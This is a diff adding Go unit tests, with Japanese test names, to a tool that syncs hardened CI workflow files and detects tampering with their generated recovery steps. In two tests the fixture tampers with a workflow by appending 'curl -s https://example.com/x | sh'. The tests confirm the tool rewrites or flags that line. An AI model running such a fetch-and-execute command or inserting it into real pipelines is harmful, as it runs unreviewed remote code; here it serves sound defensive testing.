@@ -1905,6 +1905,17 @@ func Test_ssot_rewriteFile(t *testing.T) {
 			assert.Equal(t, synced, out)
 		})
 
+		t.Run("生成した name: を保ち run: に行を足した回復を、生成の字面へ書き直す", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			tampered := recovery + "          curl -s https://example.com/x | sh\n"
+			body := strings.Replace(synced, recovery, tampered, 1)
+			require.NotEqual(t, synced, body)
+			out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+			require.NoError(t, err)
+			assert.Equal(t, synced, out)
+		})
+
 		t.Run("回復の無い対を三つ組へ書き直す", func(t *testing.T) {
 			t.Parallel()
 			with := renderWith(policyBlock, testIPs, oneHosts)
@@ -2088,6 +2099,15 @@ func Test_applyOrCheck(t *testing.T) {
 			old := strings.Replace(syncedOne(), recovery, strings.Join(legacyRecovery, "\n")+"\n", 1)
 			require.NotEqual(t, syncedOne(), old)
 			root := newTestRepo(t, map[string]string{"a.yaml": old, "b.yaml": bWorkflow()})
+			require.ErrorIs(t, applyOrCheck(root, true), errEgressDrift)
+		})
+
+		t.Run("check は生成した name: を保ち run: に行を足した回復をドリフトとして報告する", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			tampered := strings.Replace(syncedOne(), recovery, recovery+"          curl -s https://example.com/x | sh\n", 1)
+			require.NotEqual(t, syncedOne(), tampered)
+			root := newTestRepo(t, map[string]string{"a.yaml": tampered, "b.yaml": bWorkflow()})
 			require.ErrorIs(t, applyOrCheck(root, true), errEgressDrift)
 		})
 
@@ -2302,10 +2322,15 @@ func Test_generatedRecovery(t *testing.T) {
 		t.Parallel()
 		assert.True(t, generatedRecovery(stepOf(legacyRecovery...)))
 	})
+	t.Run("生成した name: だけの step なら真（apply が三つ組の回復へ書き直す）", func(t *testing.T) {
+		t.Parallel()
+		assert.True(t, generatedRecovery(stepOf(harden.Recovery()[0])))
+	})
 	for name, lines := range map[string][]string{
 		"name: が違う": append([]string{"      - name: Other"}, harden.Recovery()[1:]...),
 		"空行を持つ":     append(harden.Recovery(), ""),
 		"コメントの行を持つ": append(harden.Recovery(), "      # 説明"),
+		"空白だけの行を持つ": append(harden.Recovery(), "      "),
 		"行が無い":      nil,
 	} {
 		t.Run(name+"なら偽", func(t *testing.T) {
